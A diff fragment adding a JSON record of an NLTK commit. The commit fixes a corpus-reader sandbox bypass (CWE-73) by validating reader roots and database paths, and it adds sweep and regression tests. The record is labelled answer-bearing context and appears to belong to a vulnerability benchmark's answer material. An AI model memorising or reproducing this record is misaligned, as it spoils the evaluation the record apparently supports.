+      "sha": "bc007200d123c1a98d74c2eb230f5e06c53886b8",
+      "authored_at": "2026-08-11T06:53:39-04:00",
+      "committed_at": "2026-08-11T06:53:39-04:00",
+      "message": "fix(security): validate corpus-reader roots against the data sandbox (CWE-73)\n\nCloses GHSA-3gq4-3j92-5w49 (Corpus Reader Sandbox Bypass) and implements the\ndefense-in-depth root validation requested in review of the GHSA-p4rw fix.\n\nA caller who can supply a corpus root to a reader constructor could make NLTK\nread filesystem content OUTSIDE the pathsec data sandbox, because\n`CorpusReader.__init__` turned a string root into a PathPointer without any\npathsec validation and some readers then used raw `open()` / `sqlite3.connect()`\non the derived paths. The reported PoC showed `pathsec.open` blocking a control\npath while `PanLexLiteCorpusReader` still opened an out-of-sandbox SQLite\ndatabase (and, on the public release, `LinThesaurusCorpusReader` a raw file).\n\nFix:\n\n- `CorpusReader.__init__` now validates a string root against the sandbox\n  before it becomes a PathPointer:\n  `if pathsec.ENFORCE and isinstance(root, str): pathsec.validate_path(root, ...)`.\n  `FileSystemPathPointer` is a `str` subclass, so pointer roots are covered too.\n  Under ENFORCE an out-of-sandbox root is refused; a corpus in a custom location\n  is authorized the normal way, by registering it on `nltk.data.path`.\n\n- `PanLexLiteCorpusReader` (which does not call super().__init__ and opens its DB\n  eagerly) now routes the `db.sqlite` path through\n  `validate_path(db_path, required_root=root)` before `sqlite3.connect`, so an\n  out-of-sandbox database is refused. `LinThesaurusCorpusReader` was already\n  routed through `pathsec.open` on this branch.\n\n- `find_corpus_fileids()` validates the root before its `os.walk`, so the few\n  readers that call it before super().__init__ (propbank / timit / udhr /\n  nombank) cannot even enumerate an out-of-sandbox directory (information\n  disclosure) with a FileSystemPathPointer root.\n\nVerification (all added to the test suite):\n\n- Exhaustive sweep `test_no_corpus_reader_leaks_out_of_sandbox` dynamically\n  discovers every CorpusReader subclass, constructs and drives each with an\n  out-of-sandbox root (plain string AND FileSystemPathPointer), and instruments\n  every raw sink (`open`/`codecs.open`/`io.open`/`gzip.open`/`sqlite3.connect`/\n  `os.open`) plus enumeration sinks (`os.walk`/`listdir`/`scandir`). No reader\n  reaches a sink on the attacker root. A mutation check confirms the sweep is not\n  vacuous: reverting the PanLex fix makes it fail on the leaked `sqlite3.connect`.\n- Direct regressions for the reader-root check (string, symlink-escape,\n  FileSystemPathPointer, ENFORCE off), PanLex (out-of-sandbox refused / in-sandbox\n  loads), Lin, and `find_corpus_fileids`.\n- Legitimate use verified end-to-end: registering a custom corpus root on\n  `nltk.data.path` lets it load and read normally under ENFORCE (test_verbnet\n  updated to register its custom roots).\n\nCo-authored-by: nguyencanhthuong <<email>>",
+      "url": "https://github.com/nltk/nltk/commit/bc007200d123c1a98d74c2eb230f5e06c53886b8"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T23:49:22+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
